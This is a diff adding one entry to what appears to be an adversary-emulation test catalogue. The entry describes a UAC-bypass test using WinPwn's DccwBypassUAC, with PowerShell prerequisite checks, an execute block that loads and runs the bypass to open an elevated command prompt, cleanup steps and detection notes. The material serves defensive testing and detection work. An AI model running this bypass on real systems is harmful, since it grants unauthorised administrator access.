@@ -1499,3 +1499,75 @@ tests:
     references:
       - https://attack.mitre.org/techniques/T1548/002/
       - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: eb98aab2-9f95-499c-a69e-c62d864195bf
+    name: UAC bypass through dccw.exe and a GdiPlus.dll hijack (DccwBypassUAC)
+    description: Loads WinPwn's obfuscated dccuac.ps1, which reflectively loads the DccwBypassUAC tool into PowerShell
+      and runs it. The tool masquerades its process as explorer.exe, uses the auto-elevated IFileOperation COM object
+      to copy a malicious GdiPlus.dll into C:\Windows\System32\dccw.exe.Local, then starts dccw.exe, which loads that
+      DLL and opens an Administrator command prompt. The tool deletes the DLL itself afterwards.
+    source:
+      type: art
+      art_guid: 2b61977b-ae2d-4ae4-89cb-5c36c89586be
+      art_name: WinPwn - UAC Bypass DccwBypassUAC technique
+      changes: dccuac.ps1 comes from the hash-pinned manifest at a fixed commit (ART downloads it from master at run
+        time); ART's command only loads the script and never calls dccuacbypass, so the bypass never ran, while this
+        test calls it; it runs only unelevated as a member of Administrators with UAC not set to Always notify; the
+        payload is built into the tool and opens an elevated command prompt, which you must close yourself, because
+        an unelevated cleanup cannot stop it; the tool supports only some Windows 10 builds and reports any other
+        build as unsupported, which counts as a failure; success checks the tool reported success; cleanup checks
+        dccw.exe.Local is gone from System32.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: dccuac
+      - check: |-
+          $id = [Security.Principal.WindowsIdentity]::GetCurrent()
+          $admin = $id.Groups | Where-Object { $_.Value -eq "S-1-5-32-544" }
+          $elevated = (New-Object Security.Principal.WindowsPrincipal($id)).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+          if ($admin -and -not $elevated) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The account is a member of Administrators but the test runs unelevated (a UAC split token)
+      - check: |-
+          $v = (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" -ErrorAction SilentlyContinue).ConsentPromptBehaviorAdmin
+          if ($v -eq 2) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: UAC is not set to Always notify (ConsentPromptBehaviorAdmin is not 2)
+      - check: if (Test-Path "C:\Windows\System32\dccw.exe.Local") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: C:\Windows\System32\dccw.exe.Local does not already exist
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:dccuac}")
+        if (-not (Get-Command dccuacbypass -ErrorAction SilentlyContinue)) { Write-Error "dccuac.ps1 did not load (blocked?)"; exit 1 }
+        $out = dccuacbypass 2>&1 | Out-String
+        Write-Output $out
+        Start-Sleep -Seconds 5
+        if ($out -notmatch "exploit has been successful") { exit 1 }
+        exit 0
+    success_criteria: The tool reports the bypass worked and an Administrator command prompt opens.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "C:\Windows\System32\dccw.exe.Local") { Write-Warning "C:\Windows\System32\dccw.exe.Local is still there; remove it from an elevated prompt" }
+      verify: if (Test-Path "C:\Windows\System32\dccw.exe.Local") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Creation of C:\Windows\System32\dccw.exe.Local and a GdiPlus.dll inside it (Sysmon 11), dllhost.exe
+        hosting the elevated FileOperation COM object {3ad05575-8857-4850-9277-11b85bdb8e09} for an unelevated caller,
+        dccw.exe loading GdiPlus.dll from dccw.exe.Local (Sysmon 7), and a high-integrity cmd.exe whose parent is
+        dccw.exe; AMSI and 4104 show the reflective PE loader.
+      false_positives: None expected; dccw.exe (Display Color Calibration) is rarely run and never needs a .Local
+        folder.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/L3cr0f/DccwBypassUAC
